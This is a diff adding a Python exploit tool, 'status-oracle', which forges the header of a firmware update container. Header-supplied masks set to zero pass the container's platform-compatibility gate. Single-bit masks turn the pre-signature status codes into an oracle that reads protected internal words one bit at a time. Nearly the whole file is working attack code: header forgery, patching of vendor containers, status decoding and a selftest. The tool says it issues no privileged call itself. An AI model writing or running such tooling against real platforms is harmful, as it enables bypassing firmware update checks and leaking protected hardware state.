@@ -1,0 +1,518 @@
+#!/usr/bin/env python3
+"""status-oracle -- forge the update container's platform-compatibility gate, and read a part's
+identity out of the status code the update path returns before it authenticates anything.
+
+    status-oracle                              print the header this would emit, field by field
+    status-oracle -o hdr.bin                   write the 192-byte header
+    status-oracle --patch vendor.cru -o f.cru  forge the gate fields of a container you supply
+    status-oracle --decode 11                  what a status code says
+    status-oracle --decode 5 --header hdr.bin  what it says about the part, given that header
+    status-oracle --selftest                   round-trip a built header back through the decoder
+
+THE DEFECT. The compatibility check is `(cms_internal & hdr_mask) == hdr_expected`, and both the
+mask and the expected value are read from the container header -- the attacker's own file. A mask
+of zero makes every one of the five comparisons `0 == 0`, which holds against any part's internal
+words, so the gate authenticates nothing. The same shape read the other way is a read oracle: a
+single-bit mask with an expected value of 0 makes the status code report that bit of a
+CMS-internal word, 32 queries read a word, and five words are reachable this way. All of it runs
+before the DSA signature is checked, at ring 0, with no attempt counter and nothing written down.
+
+THIS TOOL ISSUES NOTHING. It builds and parses bytes. It writes no MSR, opens no device, makes no
+privileged call and starts no process. The one ring-0 line a reader would run is in the README
+beside this file.
+"""
+
+import argparse
+import struct
+import sys
+
+HEADER_LEN = 0xC0           # +0x08, the 192-byte update-file form; must exceed 127
+MAGIC = 0x795B6151          # +0x00, the head's only check
+FORM_WORD = 0x1F            # +0x10, the word that goes with a 192-byte header
+SIGNED_MARKER = 0x1F3D5B7B  # +0x30, the long signed form
+LIMBS = 5                   # +0x38/+0x3c, five 32-bit limbs each: the size of DSA q
+TRAILER = 40                # the (r, s) trailer, 2 x 5 limbs, outside the signature
+COMPAT_OR = 26              # the relation's OR constant on the branch measured
+
+# The five (expected, mask) pairs, in the order the image tests them. `word` is the CMS-internal
+# word each one reads and `sel` its address space; neither is reachable from the header -- no
+# gate's address operand takes anything from the container.
+PAIRS = [
+    dict(i=0, exp=0x48, mask=0x68, word="[X+0x428]", sel=20, status=4),
+    dict(i=1, exp=0x4C, mask=0x6C, word="[X+0x42c]", sel=20, status=4),
+    dict(i=2, exp=0x50, mask=0x54, word="[0x45c]", sel=6, status=11),
+    dict(i=3, exp=0x58, mask=0x5C, word="[0x43c]", sel=6, status=11),
+    dict(i=4, exp=0x60, mask=0x64, word="[0x41c]", sel=6, status=11),
+]
+
+OFF_COMPAT_VALUE = 0x78     # (OEM word | 26) - hdr[+0x7c] == hdr[+0x78], else status 20
+OFF_COMPAT_SLACK = 0x7C
+
+# The gates in image order. A status names the first one that failed, so it also reports that
+# every earlier gate passed. The two sel-20 pairs ahead of the relation gate and the relation
+# gate ahead of DSA are both measured, by a header that walked 4 -> 20 -> 5; the sel-6 pairs sit
+# between the relation gate and DSA by the image's own layout, with no sweep across that
+# boundary measured.
+GATE_ORDER = [
+    (2, "region capacity"),
+    (3, "header consistency"),
+    (4, "pairs 0-1"),
+    (20, "compat relation"),
+    (11, "pairs 2-4"),
+    (5, "DSA verification"),
+]
+
+STATUS = {
+    0: "success",
+    1: "the bignum allocator refused the declared limb counts",
+    2: "region-capacity gate, before the header is copied",
+    3: "header consistency: magic, header length, signed marker, slack, region mask",
+    4: "capability pair 0 or 1 mismatch",
+    5: "DSA verification failed -- every pre-verification gate passed",
+    6: "flash read-back mismatch",
+    8: "capability gate: an OEM-table bit is clear",
+    9: "region descriptor null or -1",
+    10: "page probe: the destination is not DRAM-backed",
+    11: "capability pair 2, 3 or 4 mismatch",
+    13: "flash device-type nibble not 1 or 2",
+    14: "region record not block-aligned",
+    19: "a predicate this record does not name",
+    20: "compat-relation mismatch",
+}
+
+# Which pairs a status implicates, and whether that status means they passed or one of them failed.
+IMPLICATES = {4: [0, 1], 11: [2, 3, 4], 5: [0, 1, 2, 3, 4]}
+PASSED = {5}
+
+
+def u32(buf, off):
+    return struct.unpack_from("<I", buf, off)[0]
+
+
+def put32(buf, off, val):
+    struct.pack_into("<I", buf, off, val & 0xFFFFFFFF)
+
+
+def build(opts):
+    """Return (bytearray, original) -- the forged container, and what it was before, or None."""
+    if opts.patch is not None:
+        with open(opts.patch, "rb") as fh:
+            raw = fh.read()
+        if len(raw) < HEADER_LEN:
+            die("%s is %d bytes; a 192-byte header does not fit" % (opts.patch, len(raw)))
+        buf = bytearray(raw)
+        if u32(buf, 0) != MAGIC:
+            die("%s does not start with the container magic 0x%08x" % (opts.patch, MAGIC))
+        original = bytes(raw)
+    else:
+        size = opts.container_size
+        buf = bytearray(size if opts.pad else HEADER_LEN)
+        put32(buf, 0x00, MAGIC)
+        put32(buf, 0x08, HEADER_LEN)
+        put32(buf, 0x0C, size)
+        put32(buf, 0x10, FORM_WORD)
+        put32(buf, 0x30, SIGNED_MARKER)
+        put32(buf, 0x38, LIMBS)
+        put32(buf, 0x3C, LIMBS)
+        put32(buf, 0x40, 0)
+        put32(buf, 0x44, 1 << opts.region)
+        original = None
+
+    # The forgery: every pair's mask and expected value to zero, so each comparison is 0 == 0.
+    for p in PAIRS:
+        put32(buf, p["exp"], 0)
+        put32(buf, p["mask"], 0)
+    for i, val in opts.pair.items():
+        put32(buf, PAIRS[i]["exp"], val)
+        put32(buf, PAIRS[i]["mask"], 0xFFFFFFFF)
+    for i, val in opts.mask.items():
+        put32(buf, PAIRS[i]["mask"], val)
+    for i, bit in opts.probe.items():
+        put32(buf, PAIRS[i]["exp"], 0)
+        put32(buf, PAIRS[i]["mask"], 1 << bit)
+
+    # The relation value is the one gate field a fixed header cannot satisfy, so it is written
+    # only when the reader has swept for it. A patched container keeps the vendor's.
+    if opts.compat_sum is not None:
+        put32(buf, OFF_COMPAT_VALUE, opts.compat_sum)
+        put32(buf, OFF_COMPAT_SLACK, 0)
+    elif opts.patch is None:
+        put32(buf, OFF_COMPAT_VALUE, 0)
+        put32(buf, OFF_COMPAT_SLACK, 0)
+    return buf, original
+
+
+def fields(buf):
+    """The header fields this tool sets or a gate reads, at their published offsets."""
+    rows = [
+        (0x00, "magic", "the head's only check"),
+        (0x04, "second header word", "no read in the image"),
+        (0x08, "header length", "first hashed word; must exceed 127"),
+        (0x0C, "container size", "total bytes"),
+        (0x10, "header-form word", "goes with the 192-byte form"),
+        (0x18, "packed CMS version", "no version compare"),
+        (0x30, "signed-file marker", "long signed form"),
+        (0x38, "r limb count", "sizes one arena allocation"),
+        (0x3C, "s limb count", "sizes one arena allocation"),
+        (0x40, "payload length", ""),
+        (0x44, "target-region mask", "bit 0 -> 8086_8001, bit 1 -> 8086_8002"),
+    ]
+    out = [(off, name, u32(buf, off), note) for off, name, note in rows]
+    for p in PAIRS:
+        tag = "pair %d" % p["i"]
+        out.append((p["exp"], tag + " expected", u32(buf, p["exp"]),
+                    "vs %s sel %d, mismatch -> status %d" % (p["word"], p["sel"], p["status"])))
+        out.append((p["mask"], tag + " mask", u32(buf, p["mask"]),
+                    "zero -> 0 == 0 on any part" if u32(buf, p["mask"]) == 0 else ""))
+    out.append((OFF_COMPAT_VALUE, "compat value", u32(buf, OFF_COMPAT_VALUE),
+                "(OEM word | %d) - hdr[+0x7c], mismatch -> status 20" % COMPAT_OR))
+    out.append((OFF_COMPAT_SLACK, "compat slack", u32(buf, OFF_COMPAT_SLACK), ""))
+    return sorted(out, key=lambda r: r[0])
+
+
+def print_fields(buf, original):
+    print("container header, %d bytes, little-endian words" % HEADER_LEN)
+    print()
+    head = "offset  field                  value" + ("       was" if original else "")
+    print(head)
+    for off, name, val, note in fields(buf):
+        line = "+0x%02x   %-21s 0x%08x" % (off, name, val)
+        if original:
+            was = u32(original, off)
+            line += "  0x%08x%s" % (was, " <--" if was != val else "")
+        if note:
+            line += "   %s" % note
+        print(line)
+    print()
+    masks = [u32(buf, p["mask"]) for p in PAIRS]
+    if not any(masks):
+        print("every pair masks to zero: the five comparisons hold against any part's words.")
+    else:
+        named = ", ".join("pair %d" % p["i"] for p, m in zip(PAIRS, masks) if m)
+        print("constrained: %s. The rest hold against any part." % named)
+    total = u32(buf, OFF_COMPAT_VALUE) + u32(buf, OFF_COMPAT_SLACK)
+    print("The relation at +0x78/+0x7c sums to %d, and no fixed value fits every part: on a part "
+          "whose own" % total)
+    print("value differs this returns status 20, which is the oracle that reads that value out.")
+
+
+def readout(code, buf):
+    """What a status code, with the header that produced it, says about the part.
+
+    Returns {"pairs": {i: {...}}, "bits": n, "relation": sum or None}. `word` is the part's
+    CMS-internal word where the status establishes it, and None where it does not.
+    """
+    if code not in STATUS:
+        die("status %d is not a code this path returns" % code)
+    out = {"pairs": {}, "bits": 0, "relation": None}
+    if code == 20 and buf is not None:
+        out["relation"] = u32(buf, OFF_COMPAT_VALUE) + u32(buf, OFF_COMPAT_SLACK)
+        out["relation_holds"] = False
+    for i in IMPLICATES.get(code, []):
+        p = PAIRS[i]
+        row = dict(pair=i, expected=None, mask=None, bits=0, word=None, bit=None,
+                   passed=code in PASSED)
+        if buf is not None:
+            row["mask"] = u32(buf, p["mask"])
+            row["expected"] = u32(buf, p["exp"])
+            if row["mask"] and code in PASSED:
+                row["bits"] = bin(row["mask"]).count("1")
+                out["bits"] += row["bits"]
+                if row["mask"] == 0xFFFFFFFF:
+                    row["word"] = row["expected"]
+        out["pairs"][i] = row
+
+    # A one-bit mask with an expected value of 0 or of the bit itself turns the status into that
+    # bit of the part's word -- but only where the status names one pair, or where it passed.
+    live = [i for i, row in out["pairs"].items() if row["mask"]]
+    for row in out["pairs"].values():
+        m = row["mask"]
+        if not m or m & (m - 1) or row["expected"] not in (0, m):
+            continue
+        if row["passed"] or len(live) == 1:
+            matched = row["passed"]
+            is_set = (row["expected"] == m) if matched else (row["expected"] == 0)
+            row["bit"] = (m.bit_length() - 1, 1 if is_set else 0)
+
+    if code in PASSED and buf is not None:
+        out["relation"] = u32(buf, OFF_COMPAT_VALUE) + u32(buf, OFF_COMPAT_SLACK)
+        out["relation_holds"] = True
+    return out
+
+
+def decode(code, buf):
+    read = readout(code, buf)
+    print("status %d -- %s" % (code, STATUS[code]))
+
+    order = [n for n, _ in GATE_ORDER]
+    if code in order:
+        earlier = [label for n, label in GATE_ORDER[:order.index(code)]]
+        later = [label for n, label in GATE_ORDER[order.index(code) + 1:]]
+        if earlier:
+            print("passed first: " + ", ".join(earlier))
+        if later and code != 5:
+            print("not reached:  " + ", ".join(later))
+    print()
+
+    if code == 2:
+        print("identity: the region's declared capacity, [desc+4], read before any header is.")
+        print("Two gates return 2; a zeroed buffer separates them, and about 21 queries bisect")
+        print("the dword count for the boundary. Both builds tried answered 720 KB and 640 KB,")
+        print("so this site is not a fingerprint.")
+        return
+    if code == 20:
+        print("identity: the relation value, (OEM word | %d) at +0x614 of the part's OEM table."
+              % COMPAT_OR)
+        if read["relation"] is None:
+            print("A 256-step sweep of +0x78 reads it exactly; status leaves 20 when it hits.")
+        else:
+            print("This header sums to %d, so the part's value is not %d."
+                  % (read["relation"], read["relation"]))
+        return
+    if not read["pairs"]:
+        print("no identity field: this status is not one of the oracle sites.")
+        return
+
+    for i, row in sorted(read["pairs"].items()):
+        p = PAIRS[i]
+        tag = "pair %d  +0x%02x/+0x%02x  %-11s sel %2d" % (i, p["exp"], p["mask"], p["word"],
+                                                           p["sel"])
+        if row["mask"] is None:
+            print("%s   32 queries read the word, one bit per query" % tag)
+        elif row["mask"] == 0:
+            print("%s   mask 0        no information" % tag)
+        elif row["word"] is not None:
+            print("%s   word = 0x%08x   (%d bits)" % (tag, row["word"], row["bits"]))
+        elif row["passed"]:
+            print("%s   word & 0x%08x = 0x%08x   (%d bits)"
+                  % (tag, row["mask"], row["expected"], row["bits"]))
+        else:
+            print("%s   word & 0x%08x != 0x%08x" % (tag, row["mask"], row["expected"]))
+        if row["bit"]:
+            print("%s   bit %d of the word is %d" % (" " * len(tag), row["bit"][0], row["bit"][1]))
+
+    live = [i for i, row in read["pairs"].items() if row["mask"]]
+    if buf is not None and code not in PASSED:
+        if len(live) == 1:
+            print()
+            print("one pair carries a mask, so the mismatch is pair %d's." % live[0])
+        elif len(live) > 1:
+            print()
+            print("%d pairs carry a mask, so the status does not say which failed; mask one at a "
+                  "time." % len(live))
+    if read["bits"]:
+        print()
+        print("%d bits of part identity, plus the relation value %d."
+              % (read["bits"], read["relation"]))
+    if 2 in read["pairs"]:
+        print("Pairs 2-4 are the three words the translation database's integrity value hashes.")
+
+
+def selftest():
+    """Build a header, parse it back, and assert the fields. Clauses are independent."""
+    checks = []
+
+    def ok(name, got, want):
+        checks.append((name, got == want, got, want))
+
+    words = [0x11223344, 0x00000000, 0x229B3189, 0x00AC3A53, 0x00006D9E]
+    opts = fake(pair={i: w for i, w in enumerate(words)}, compat_oem=111)
+    buf, _ = build(opts)
+
+    # Every clause states its value outright. A clause that compared the emitted word against
+    # the constant the emitter used would pass however that constant was set.
+    ok("header length", len(buf), 192)
+    ok("magic bytes at +0x00", bytes(buf[0x00:0x04]), b"\x51\x61\x5b\x79")
+    ok("header length at +0x08", u32(buf, 0x08), 192)
+    ok("header length clears 127", u32(buf, 0x08) > 127, True)
+    ok("form word at +0x10", u32(buf, 0x10), 0x1F)
+    ok("signed marker at +0x30", bytes(buf[0x30:0x34]), b"\x7b\x5b\x3d\x1f")
+    ok("r limbs at +0x38", u32(buf, 0x38), 5)
+    ok("s limbs at +0x3c", u32(buf, 0x3C), 5)
+    ok("region mask at +0x44", u32(buf, 0x44), 1)
+
+    for p, want in zip(PAIRS, words):
+        ok("pair %d expected at +0x%02x" % (p["i"], p["exp"]), u32(buf, p["exp"]), want)
+        ok("pair %d mask at +0x%02x" % (p["i"], p["mask"]), u32(buf, p["mask"]), 0xFFFFFFFF)
+    ok("relation value at +0x78", u32(buf, OFF_COMPAT_VALUE), 127)
+    ok("relation slack at +0x7c", u32(buf, OFF_COMPAT_SLACK), 0)
+
+    # The round trip: the built header goes back through the decoder, and the words it reports
+    # off a status 5 are the ones built in.
+    five = readout(5, buf)
+    ok("status 5 words", [five["pairs"][i]["word"] for i in range(5)], words)
+    ok("status 5 bits", five["bits"], 160)
+    ok("status 5 relation", five["relation"], 127)
+    ok("status 5 pair set", sorted(five["pairs"]), [0, 1, 2, 3, 4])
+
+    # A failing status establishes no word, and names only its own pairs.
+    four = readout(4, buf)
+    ok("status 4 pair set", sorted(four["pairs"]), [0, 1])
+    ok("status 4 words", [four["pairs"][i]["word"] for i in (0, 1)], [None, None])
+    ok("status 4 bits", four["bits"], 0)
+    eleven = readout(11, buf)
+    ok("status 11 pair set", sorted(eleven["pairs"]), [2, 3, 4])
+    ok("status 11 bits", eleven["bits"], 0)
+    ok("status 3 carries nothing", readout(3, buf), {"pairs": {}, "bits": 0, "relation": None})
+    ok("status 2 carries no pair", readout(2, buf)["pairs"], {})
+    twenty = readout(20, buf)
+    ok("status 20 relation", (twenty["relation"], twenty["relation_holds"]), (127, False))
+
+    # The forged default: nothing constrains any part.
+    plain, _ = build(fake())
+    ok("default masks", [u32(plain, p["mask"]) for p in PAIRS], [0] * 5)
+    ok("default expected", [u32(plain, p["exp"]) for p in PAIRS], [0] * 5)
+
+    # One-bit probe: the readout query itself.
+    probe, _ = build(fake(probe={2: 17}))
+    ok("probe mask at +0x54", u32(probe, PAIRS[2]["mask"]), 1 << 17)
+    ok("probe expected at +0x50", u32(probe, PAIRS[2]["exp"]), 0)
+    ok("probe leaves pair 3 open", u32(probe, PAIRS[3]["mask"]), 0)
+    ok("probe, status 11 -> the bit is set", readout(11, probe)["pairs"][2]["bit"], (17, 1))
+    ok("probe, status 5 -> the bit is clear", readout(5, probe)["pairs"][2]["bit"], (17, 0))
+    ok("probe, status 5 yields one bit", readout(5, probe)["bits"], 1)
+    ok("probe, unmasked pair stays silent", readout(5, probe)["pairs"][3]["bit"], None)
+    ok("full mask is not a bit", readout(5, buf)["pairs"][0]["bit"], None)
+
+    # The layout itself: pairs 0-1 hold the mask 0x20 above the expected value, pairs 2-4 adjacent.
+    ok("pair 0 stride", PAIRS[0]["mask"] - PAIRS[0]["exp"], 0x20)
+    ok("pair 2 stride", PAIRS[2]["mask"] - PAIRS[2]["exp"], 0x04)
+    ok("pair statuses", [p["status"] for p in PAIRS], [4, 4, 11, 11, 11])
+
+    width = max(len(n) for n, _, _, _ in checks)
+    bad = 0
+    for name, good, got, want in checks:
+        print("%-*s  %s" % (width, name, "ok" if good else "FAIL"))
+        if not good:
+            bad += 1
+            print("%-*s  got %r, want %r" % (width, "", got, want))
+    print()
+    print("%d clauses, %d failed" % (len(checks), bad))
+    return 1 if bad else 0
+
+
+class fake(object):
+    """The option set build() reads, for the selftest, without going through argparse."""
+
+    def __init__(self, pair=None, mask=None, probe=None, compat_oem=None, compat_sum=None):
+        self.patch = None
+        self.pair = pair or {}
+        self.mask = mask or {}
+        self.probe = probe or {}
+        self.region = 0
+        self.pad = False
+        self.container_size = HEADER_LEN + TRAILER
+        self.compat_sum = compat_sum if compat_oem is None else (compat_oem | COMPAT_OR)
+
+
+def perturb(name):
+    """Change one constant, so the selftest has to notice. For showing it can fail."""
+    global MAGIC, COMPAT_OR
+    if name == "magic":
+        MAGIC ^= 1
+    elif name == "pair2":
+        PAIRS[2]["exp"], PAIRS[2]["mask"] = PAIRS[2]["mask"], PAIRS[2]["exp"]
+    elif name == "compat-or":
+        COMPAT_OR = 10
+    else:
+        die("unknown perturbation %r" % name)
+    print("perturbed: %s" % name)
+
+
+def kv(text, what):
+    if "=" in text:
+        left, right = text.split("=", 1)
+    elif ":" in text:
+        left, right = text.split(":", 1)
+    else:
+        die("%s wants N=VALUE, got %r" % (what, text))
+    try:
+        i = int(left, 0)
+        v = int(right, 0)
+    except ValueError:
+        die("%s wants numbers, got %r" % (what, text))
+    if not 0 <= i < len(PAIRS):
+        die("there are %d pairs, 0 to %d; got %d" % (len(PAIRS), len(PAIRS) - 1, i))
+    return i, v
+
+
+def die(msg):
+    sys.stderr.write("status-oracle: %s\n" % msg)
+    raise SystemExit(2)
+
+
+def main(argv=None):
+    ap = argparse.ArgumentParser(
+        prog="status-oracle",
+        description="Forge the update container's platform-compatibility gate, and decode the "
+                    "part identity a pre-authentication status code carries. Builds and parses "
+                    "bytes only: it issues no MSR write and runs nothing.",
+        epilog="With no -o, nothing is written and the header is printed field by field.")
+    ap.add_argument("-o", metavar="FILE", help="write the container to FILE")
+    ap.add_argument("--patch", metavar="FILE",
+                    help="forge the gate fields of a container you supply, keeping its other "
+                         "fields; this is the form the readouts were measured with")
+    ap.add_argument("--pair", metavar="N=VALUE", action="append", default=[],
+                    help="assert pair N's whole word: expected = VALUE, mask = 0xffffffff")
+    ap.add_argument("--mask", metavar="N=VALUE", action="append", default=[],
+                    help="set pair N's mask only")
+    ap.add_argument("--probe", metavar="N:BIT", action="append", default=[],
+                    help="one readout query: pair N masked to BIT, expected 0")
+    ap.add_argument("--compat-sum", metavar="N", type=lambda s: int(s, 0),
+                    help="the +0x78/+0x7c relation value a sweep recovered; left alone under "
+                         "--patch and zero otherwise")
+    ap.add_argument("--compat-oem", metavar="N", type=lambda s: int(s, 0),
+                    help="the part's OEM word at +0x614; the relation value is N | %d" % COMPAT_OR)
+    ap.add_argument("--region", metavar="N", type=int, default=0, choices=range(5),
+                    help="target-region mask bit (default 0, for 8086_8001)")
+    ap.add_argument("--container-size", metavar="N", type=lambda s: int(s, 0),
+                    default=HEADER_LEN + TRAILER, help="the +0x0c size word")
+    ap.add_argument("--pad", action="store_true",
+                    help="write the whole declared container, zero payload and zero trailer")
+    ap.add_argument("--decode", metavar="STATUS", type=lambda s: int(s, 0),
+                    help="print what an observed status code carries")
+    ap.add_argument("--header", metavar="FILE",
+                    help="the header that produced --decode's status, for the field values")
+    ap.add_argument("--selftest", action="store_true",
+                    help="build a header, parse it back, assert every field")
+    ap.add_argument("--perturb", metavar="NAME", choices=["magic", "pair2", "compat-or"],
+                    help="break one constant first, to show the selftest can fail")
+    opts = ap.parse_args(argv)
+
+    if opts.perturb:
+        perturb(opts.perturb)
+    if opts.selftest:
+        return selftest()
+
+    opts.pair = dict(kv(t, "--pair") for t in opts.pair)
+    opts.mask = dict(kv(t, "--mask") for t in opts.mask)
+    opts.probe = dict(kv(t, "--probe") for t in opts.probe)
+    for i in opts.probe:
+        if i in opts.pair or i in opts.mask:
+            die("pair %d is set twice" % i)
+    if opts.compat_oem is not None:
+        opts.compat_sum = opts.compat_oem | COMPAT_OR
+
+    if opts.decode is not None:
+        buf = None
+        if opts.header:
+            with open(opts.header, "rb") as fh:
+                raw = fh.read()
+            if len(raw) < HEADER_LEN:
+                die("%s is %d bytes; a 192-byte header does not fit" % (opts.header, len(raw)))
+            buf = bytearray(raw)
+        decode(opts.decode, buf)
+        return 0
+
+    buf, original = build(opts)
+    if opts.o:
+        with open(opts.o, "wb") as fh:
+            fh.write(buf)
+        print("%s: %d bytes" % (opts.o, len(buf)))
+        return 0
+    print_fields(buf, original)
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
